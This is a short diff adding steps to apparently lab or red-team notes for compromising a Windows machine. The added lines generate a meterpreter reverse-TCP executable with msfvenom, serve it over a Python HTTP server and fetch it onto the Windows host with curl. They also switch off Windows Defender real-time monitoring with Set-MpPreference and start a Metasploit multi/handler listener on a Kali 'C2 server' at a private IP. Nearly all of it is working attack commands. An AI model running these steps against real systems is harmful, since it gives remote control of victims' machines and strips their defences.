@@ -232,6 +232,28 @@ C:\temp\12_system_info.txt
 
 1. Create a meterpreter payload for windows VM
 
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.41 LPORT=5555 -f exe > exfil.exe
 
+# open a channel to curl through
+python3 -m http.server 8000
+```
+- On windows Disable defender and curl the payload 
+```
+curl.exe http://10.0.17.41:8000/exfil.exe -o exfil.exe
 
+Set-MpPreference -DisableRealtimeMonitoring $true
+```
 
+2. Start a listiner on Kali C2 Server 
+```
+# open msfvenom console with sudo
+sudo msfconsole -q
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.41
+set LPORT 5555
+set ExitOnSession false
+exploit -j
+```
